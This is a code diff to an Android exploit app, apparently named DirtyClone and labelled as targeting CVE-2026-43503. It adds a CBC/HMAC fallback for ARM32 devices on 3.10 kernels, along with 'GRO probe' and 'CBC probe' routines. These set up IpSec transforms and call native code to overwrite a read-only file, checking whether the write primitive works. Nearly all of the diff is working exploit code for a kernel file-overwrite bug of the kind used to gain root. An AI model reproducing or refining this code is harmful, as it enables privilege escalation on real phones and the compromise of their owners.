@@ -1,6 +1,7 @@
 package com.example.dirtyclone;
 
 import android.app.Activity;
+import android.system.Os;
 import android.net.IpSecAlgorithm;
 import android.net.IpSecManager;
 import android.net.IpSecTransform;
@@ -21,11 +22,17 @@ import com.dirty.clone.Native;
 
 import java.io.ByteArrayOutputStream;
 import java.io.BufferedReader;
+import java.io.File;
+import java.io.FileInputStream;
+import java.io.FileOutputStream;
 import java.io.FileReader;
 import java.io.InputStream;
 import java.io.InputStreamReader;
 import java.net.DatagramSocket;
 import java.net.InetAddress;
+import java.util.Arrays;
+import javax.crypto.Cipher;
+import javax.crypto.spec.SecretKeySpec;
 
 /**
  * DirtyClone (CVE-2026-43503).
@@ -64,9 +71,11 @@ public final class DirtyCloneActivity extends Activity {
             0x59,0x49,0x4e,0x49,0x54,0x5f,0x43,0x42,
             0x43,0x5f,0x4d,0x4f,0x44,0x45,0x21,0x21
     };
-    /* Keep the legacy CBC experiment available in native code, but the
-     * DirtyClone path itself is the GCM/GRO primitive on every ABI. */
-    private static final boolean USE_ARM32_CBC_FALLBACK = false;
+    /* Linux 3.10 vendor kernels commonly expose the legacy qcom-authenc
+     * transform but accept the GCM packet path without applying it.  Select
+     * CBC/HMAC only for that old ARM32 family; newer ARM32 devices retain the
+     * GCM path. */
+    private static final boolean USE_ARM32_CBC_FALLBACK = true;
 
     private TextView output;
     private Button startButton;
@@ -132,6 +141,16 @@ public final class DirtyCloneActivity extends Activity {
         restoreButton.setEnabled(false);
         restoreButton.setOnClickListener(v -> restore());
         row.addView(restoreButton);
+
+        Button probeButton = new Button(this);
+        probeButton.setText("CBC probe");
+        probeButton.setOnClickListener(v -> runCbcProbe());
+        row.addView(probeButton);
+
+        Button groProbeButton = new Button(this);
+        groProbeButton.setText("GRO probe");
+        groProbeButton.setOnClickListener(v -> runGroProbe());
+        row.addView(groProbeButton);
         root.addView(row);
 
         output = new TextView(this);
@@ -193,6 +212,17 @@ public final class DirtyCloneActivity extends Activity {
         }
     }
 
+    private boolean useArm32CbcFallback() {
+        if (!"armeabi-v7a".equals(Build.SUPPORTED_ABIS[0])
+                || !USE_ARM32_CBC_FALLBACK) return false;
+        try {
+            String release = Os.uname().release;
+            return release != null && release.startsWith("3.10.");
+        } catch (Throwable ignored) {
+            return false;
+        }
+    }
+
     private static final class Sa implements AutoCloseable {
         IpSecTransform transform;
         IpSecManager.UdpEncapsulationSocket encap;
@@ -207,6 +237,10 @@ public final class DirtyCloneActivity extends Activity {
     }
 
     private Sa newSa() throws Exception {
+        return newSa(useArm32CbcFallback());
+    }
+
+    private Sa newSa(boolean forceCbc) throws Exception {
         IpSecManager ipsec = (IpSecManager) getSystemService(IPSEC_SERVICE);
         if (ipsec == null) throw new IllegalStateException("IpSecManager unavailable");
         Sa sa = new Sa();
@@ -219,23 +253,105 @@ public final class DirtyCloneActivity extends Activity {
         }
         sa.senderPort = senderPort;
         IpSecTransform.Builder builder = new IpSecTransform.Builder(this);
-        if ("armeabi-v7a".equals(Build.SUPPORTED_ABIS[0]) && USE_ARM32_CBC_FALLBACK) {
-            sa.keyMaterial = new byte[ARM32_AES_KEY.length + ARM32_HMAC_KEY.length];
-            System.arraycopy(ARM32_AES_KEY, 0, sa.keyMaterial, 0, ARM32_AES_KEY.length);
-            System.arraycopy(ARM32_HMAC_KEY, 0, sa.keyMaterial,
-                    ARM32_AES_KEY.length, ARM32_HMAC_KEY.length);
+        if (forceCbc) {
+            /* The legacy 3.10 XFRM path used by the original ARM32 runner
+             * accepts encryption-only CBC packets. Authentication changes
+             * the ESP length/profile and is rejected before decrypt on this
+             * family, so pass only the AES key to native code. */
+            sa.keyMaterial = ARM32_AES_KEY.clone();
             builder.setEncryption(new IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC,
-                    ARM32_AES_KEY))
-                    .setAuthentication(new IpSecAlgorithm(
-                            IpSecAlgorithm.AUTH_HMAC_SHA256, ARM32_HMAC_KEY, 128));
+                    ARM32_AES_KEY));
         } else {
             builder.setAuthenticatedEncryption(new IpSecAlgorithm(
                     IpSecAlgorithm.AUTH_CRYPT_AES_GCM, GRO_KEY, 128));
             sa.keyMaterial = new byte[0];
         }
-        sa.transform = builder.setIpv4Encapsulation(sa.encap, senderPort)
+        sa.transform = builder.setIpv4Encapsulation(sa.encap, sa.senderPort)
                 .buildTransportModeTransform(lo, sa.spi);
         return sa;
+    }
+
+    private void runGroProbe() {
+        new Thread(() -> {
+            File probe = null;
+            Sa sa = null;
+            try {
+                probe = File.createTempFile("dirtyclone_gro_", ".bin", getCacheDir());
+                byte[] page = new byte[4096];
+                page[0] = 0x41;
+                try (FileOutputStream out = new FileOutputStream(probe)) {
+                    out.write(page);
+                    out.getFD().sync();
+                }
+                if (!probe.setReadOnly()) throw new IllegalStateException("probe file read-only failed");
+                /* Force the original authenticated GCM profile even on the
+                 * legacy ARM32 device; this is the CVE-2026-43503 primitive
+                 * itself, kept separate from the CBC compatibility probe. */
+                sa = newSa(false);
+                String nativeResult = Native.nativeGroProbe(
+                        sa.encap.getPort(), sa.senderPort, sa.spi.getSpi(),
+                        probe.getAbsolutePath(), 0, 0x42, 1);
+                int actual;
+                try (FileInputStream in = new FileInputStream(probe)) {
+                    actual = in.read();
+                }
+                report("GRO probe: " + nativeResult + " file="
+                        + (actual == 0x42 ? "UPDATED" : String.format("0x%02x", actual)) + "\n");
+            } catch (Throwable t) {
+                report("GRO probe error: " + t + "\n");
+            } finally {
+                if (sa != null) sa.close();
+                if (probe != null && probe.exists() && !probe.delete())
+                    report("GRO probe cleanup failed\n");
+            }
+        }, "DirtyClone-gro-probe").start();
+    }
+
+    private void runCbcProbe() {
+        if (!useArm32CbcFallback()) {
+            report("CBC probe is enabled only for the ARM32 3.10 profile.\n");
+            return;
+        }
+        new Thread(() -> {
+            File probe = null;
+            Sa sa = null;
+            try {
+                byte[] expected = new byte[] {
+                        0x04,(byte)0xd2,0x04,(byte)0xd3,0x00,0x0e,0x00,0x00,
+                        'D','C','T','E','S','T',0x00,17
+                };
+                Cipher aes = Cipher.getInstance("AES/ECB/NoPadding");
+                aes.init(Cipher.ENCRYPT_MODE, new SecretKeySpec(ARM32_AES_KEY, "AES"));
+                byte[] original = aes.doFinal(expected);
+                probe = File.createTempFile("dirtyclone_cbc_", ".bin", getCacheDir());
+                try (FileOutputStream out = new FileOutputStream(probe)) {
+                    out.write(original);
+                    out.getFD().sync();
+                }
+                if (!probe.setReadOnly()) throw new IllegalStateException("probe file read-only failed");
+                sa = newSa();
+                String nativeResult = Native.nativeCbcProbe(
+                        sa.encap.getPort(), sa.senderPort, sa.spi.getSpi(),
+                        probe.getAbsolutePath(), 0, 1);
+                byte[] actual = new byte[16];
+                try (FileInputStream in = new FileInputStream(probe)) {
+                    int at = 0;
+                    while (at < actual.length) {
+                        int n = in.read(actual, at, actual.length - at);
+                        if (n < 0) break;
+                        at += n;
+                    }
+                }
+                report("CBC probe: " + nativeResult + " file="
+                        + (Arrays.equals(actual, expected) ? "UPDATED" : "UNCHANGED") + "\n");
+            } catch (Throwable t) {
+                report("CBC probe error: " + t + "\n");
+            } finally {
+                if (sa != null) sa.close();
+                if (probe != null && probe.exists() && !probe.delete())
+                    report("CBC probe cleanup failed\n");
+            }
+        }, "DirtyClone-cbc-probe").start();
     }
 
     private void acquireExploitWakeLock() {
